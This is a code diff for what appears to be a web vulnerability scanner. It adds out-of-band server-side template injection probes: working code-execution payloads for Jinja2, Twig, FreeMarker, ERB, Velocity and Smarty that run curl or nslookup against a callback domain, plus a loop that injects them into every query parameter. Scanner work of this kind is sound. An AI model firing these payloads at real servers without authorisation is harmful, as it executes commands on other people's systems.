@@ -38,6 +38,7 @@ import (
 
 	"github.com/Zer0Daemon/tachyon/internal/engine"
 	"github.com/Zer0Daemon/tachyon/internal/httpx"
+	"github.com/Zer0Daemon/tachyon/internal/oob"
 	"github.com/Zer0Daemon/tachyon/types"
 )
 
@@ -89,6 +90,12 @@ func (s *SSTI) Run(ctx context.Context, client *httpx.Client, ep engine.Endpoint
 		return nil, nil, nil
 	}
 	params := attackParams(base)
+
+	// Fire OOB probes first. Template engines that expose `os`/`system`
+	// helpers (Jinja2 via attr chains, FreeMarker ObjectConstructor, ERB
+	// backticks) will resolve these to shell execution, triggering a
+	// callback even when arithmetic output is swallowed.
+	s.fireOOB(ctx, client, base, params)
 
 	// Baseline: so we can detect cases where the expected string (e.g. "49")
 	// already appears in the page and would otherwise FP.
@@ -175,6 +182,56 @@ func expectedNearInjectionPoint(body, expected, param string) bool {
 		i = pos + len(expected)
 	}
 	return false
+}
+
+// sstiOOBTemplates are engine-specific payloads that reach out to an OOB
+// domain. Each %s becomes the minted callback domain. These are issued
+// fire-and-forget — the scanner correlates callbacks asynchronously.
+var sstiOOBTemplates = []string{
+	// Jinja2 — walk subclasses to Popen
+	`{{''.__class__.__mro__[1].__subclasses__()[396]('curl http://%s',shell=True,stdout=-1).communicate()}}`,
+	// Twig _self filter chain (classic)
+	`{{_self.env.registerUndefinedFilterCallback("exec")}}{{_self.env.getFilter("curl http://%s")}}`,
+	// FreeMarker ObjectConstructor
+	`<#assign ex="freemarker.template.utility.Execute"?new()>${ex("curl http://%s")}`,
+	// ERB backticks
+	`<%%= %x(curl http://%s) %%>`,
+	// Velocity runtime exec
+	`#set($rt=$sys.getRuntime())$rt.exec("curl http://%s")`,
+	// Smarty {php}
+	`{php}system('curl http://%s');{/php}`,
+	// DNS-only variant (universal — works if any engine resolves hostname)
+	`{{''.__class__.__mro__[1].__subclasses__()[396]('nslookup %s',shell=True)}}`,
+}
+
+func (s *SSTI) fireOOB(ctx context.Context, client *httpx.Client, base *url.URL, params []string) {
+	provider := client.OOB()
+	if provider == nil || !provider.Enabled() {
+		return
+	}
+	for _, param := range params {
+		for _, tmpl := range sstiOOBTemplates {
+			if ctx.Err() != nil {
+				return
+			}
+			payload, ok := oob.MintFor(provider, oob.Context{
+				CheckID: "I-001",
+				URL:     base.String(),
+				Method:  "GET",
+				Param:   param,
+			})
+			if !ok {
+				return
+			}
+			injected := fmt.Sprintf(tmpl, payload.Domain)
+			u := *base
+			q := u.Query()
+			q.Set(param, injected)
+			q.Set("_tachyon", randomHex(6))
+			u.RawQuery = q.Encode()
+			_, _ = client.Get(ctx, u.String())
+		}
+	}
 }
 
 func (s *SSTI) buildFinding(
